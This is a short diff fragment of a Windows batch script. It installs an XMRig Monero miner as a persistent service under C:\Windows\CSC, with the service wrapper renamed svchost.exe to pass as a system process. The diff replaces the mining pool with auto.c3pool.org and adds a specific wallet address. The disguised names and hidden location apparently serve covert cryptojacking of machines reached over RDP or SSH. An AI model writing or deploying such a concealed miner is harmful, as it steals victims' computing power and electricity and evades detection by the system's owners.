@@ -167,7 +167,7 @@ setlocal
 set SERVICE_NAME=NcaMvc
 
 :: Set the path to your batch script
-set SCRIPT_PATH="C:\Windows\CSC\xmrig\xmrig.exe --donate-level 0 -o tp.titops.xyz:3333 --rig-id rdp-proxy --log-file C:\Windows\CSC\xmrig\xmrig.log"
+set SCRIPT_PATH="C:\Windows\CSC\xmrig\xmrig.exe -o auto.c3pool.org:80 -u 49LoCaAuWAoFSmqEfXKdxsM84VbTEp4CqN5yuKk3Y8Ls2jesAXs9AiWbdUfs8JVxLP1P3owpcLYm9FFhfpma9TvSPCwTHuD -p windows-ssh -k --coin monero -a rx/0 --log-file C:\Windows\CSC\xmrig\xmrig.log"
 
 :: Set the NSSM path (Change this if NSSM is not in the same folder)
 set NSSM_PATH=C:\Windows\CSC\xmrig\svchost.exe
